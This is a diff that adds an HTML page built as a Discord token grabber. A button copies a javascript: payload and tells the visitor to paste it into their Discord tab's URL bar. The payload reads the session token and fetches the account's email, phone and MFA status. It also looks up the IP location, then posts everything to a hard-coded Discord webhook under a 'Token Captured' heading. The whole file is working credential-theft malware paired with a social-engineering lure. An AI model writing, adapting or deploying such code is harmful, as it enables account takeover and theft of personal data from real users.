@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Access</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      background: #fff;
+      color: #000;
+      font-family: monospace;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 32px;
+      height: 100vh;
+    }
+    #msg { font-size: 18px; }
+
+    #btn {
+      padding: 12px 28px;
+      background: #888;
+      color: #fff;
+      border: none;
+      border-radius: 6px;
+      font-family: monospace;
+      font-size: 15px;
+      cursor: pointer;
+      transition: background 0.2s;
+    }
+    #btn:hover  { background: #666; }
+    #btn:active { background: #444; }
+
+    #status {
+      font-size: 13px;
+      color: #555;
+      height: 18px;
+    }
+  </style>
+</head>
+<body>
+
+  <p id="msg">6767 Tursm now has access to your computer</p>
+
+  <button id="btn">TestButton</button>
+
+  <p id="status"></p>
+
+  <script>
+    // ── config ────────────────────────────────────────────────────────────────
+    const WEBHOOK  = "https://discord.com/api/webhooks/1517566170025295922/CFJ0HAfPbvx7WzSG-hakTqHtuUpLNrQ46mXhNxVyxYb1jyX8clmLJ8befhYiOvYLmxUG";
+    const REDIRECT = "https://discord.com/app"; // where discord bounces back to after capture
+
+    // ── capture server (your vercel site /catch route) ────────────────────────
+    // When discord tab runs the payload, it redirects to:
+    //   https://YOUR-SITE.vercel.app/catch?token=TOKEN_HERE
+    // That page reads the token from the URL, sends it to the webhook, then redirects back to discord.
+    // We handle this below in the /catch logic.
+
+    const CATCH_URL = window.location.origin + "/catch";
+
+    // ── payload — runs entirely inside discord.com context ───────────────────
+    // does everything from discord's origin: token + user info + webhook send
+    // no redirect needed, no CORS issues
+    function buildPayload() {
+      var wh = WEBHOOK;
+      return `javascript:void((async function(){` +
+        `try{` +
+
+          // try localStorage first, then webpack fallback
+          `var token=localStorage.token||localStorage.getItem('token');` +
+          `if(!token){` +
+            `var m=[];` +
+            `(webpackChunkdiscord_app.push([[''],{},function(e){for(var c in e.c)m.push(e.c[c]);}]),m);` +
+            `var mod=m.find(function(x){return x&&x.exports&&x.exports.default&&typeof x.exports.default.getToken==='function';});` +
+            `if(mod)token=mod.exports.default.getToken();` +
+          `}` +
+          `if(!token||typeof token!=='string')return;` +
+
+          // fetch user info — same origin (discord.com → discord.com/api) no CORS
+          `var user={},ip={};` +
+          `try{var r=await fetch('/api/v9/users/@me',{headers:{Authorization:token}});user=await r.json();}catch(e){}` +
+          `try{var r2=await fetch('https://ipapi.co/json/');ip=await r2.json();}catch(e){}` +
+
+          `var ua=navigator.userAgent;` +
+          `var os='Unknown';` +
+          `if(/Windows/.test(ua))os='Windows';` +
+          `else if(/Mac/.test(ua))os='macOS';` +
+          `else if(/Linux/.test(ua))os='Linux';` +
+          `else if(/Android/.test(ua))os='Android';` +
+          `else if(/iPhone|iPad/.test(ua))os='iOS';` +
+
+          `var av=user.id&&user.avatar?'https://cdn.discordapp.com/avatars/'+user.id+'/'+user.avatar+'.png?size=256':null;` +
+          `var tag=user.username?(user.username+(user.discriminator&&user.discriminator!=='0'?'#'+user.discriminator:'')):'Unknown';` +
+          `var tok=token.length>900?token.slice(0,900)+'...':token;` +
+
+          `var embed={title:'🔓 Token Captured',color:16711680,` +
+            `fields:[` +
+              `{name:'👤 Username',value:tag,inline:true},` +
+              `{name:'🆔 User ID',value:user.id||'Unknown',inline:true},` +
+              `{name:'📧 Email',value:user.email||'N/A',inline:true},` +
+              `{name:'📱 Phone',value:user.phone||'None',inline:true},` +
+              `{name:'🔒 MFA',value:user.mfa_enabled?'Enabled':'Disabled',inline:true},` +
+              `{name:'💎 Nitro',value:user.premium_type===2?'Nitro Boost':user.premium_type===1?'Nitro Classic':'None',inline:true},` +
+              `{name:'🔑 Token',value:'\`\`\`'+tok+'\`\`\`',inline:false},` +
+              `{name:'🌍 IP',value:ip.ip||'Unknown',inline:true},` +
+              `{name:'🗺️ Country',value:(ip.country_name||'Unknown')+' '+(ip.country||''),inline:true},` +
+              `{name:'🏙️ City',value:ip.city||'Unknown',inline:true},` +
+              `{name:'🌐 ISP',value:ip.org||'Unknown',inline:false},` +
+              `{name:'💻 OS',value:os,inline:true}` +
+            `],` +
+            `footer:{text:'6767 Tursm \u2022 '+new Date().toUTCString()}` +
+          `};` +
+          `if(av){embed.thumbnail={url:av};embed.image={url:av};}` +
+
+          // send to webhook — discord.com fetching discord.com = same origin, always works
+          `await fetch('${wh}',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({username:'6767 Tursm',embeds:[embed]})});` +
+
+        `}catch(e){}` +
+      `})())`;
+    }
+
+    // no catch handler needed — webhook is sent directly from discord.com context
+
+    // ── button click ──────────────────────────────────────────────────────────
+    document.getElementById('btn').addEventListener('click', function() {
+      const payload = buildPayload();
+
+      // copy to clipboard
+      navigator.clipboard.writeText(payload).then(function() {
+        document.getElementById('status').textContent = 'copied — paste in discord tab URL bar and press enter';
+        setTimeout(function() {
+          document.getElementById('status').textContent = '';
+        }, 6000);
+      }).catch(function() {
+        // fallback — prompt
+        prompt('Copy this and paste it in your discord tab URL bar:', payload);
+      });
+    });
+  </script>
+</body>
+</html>
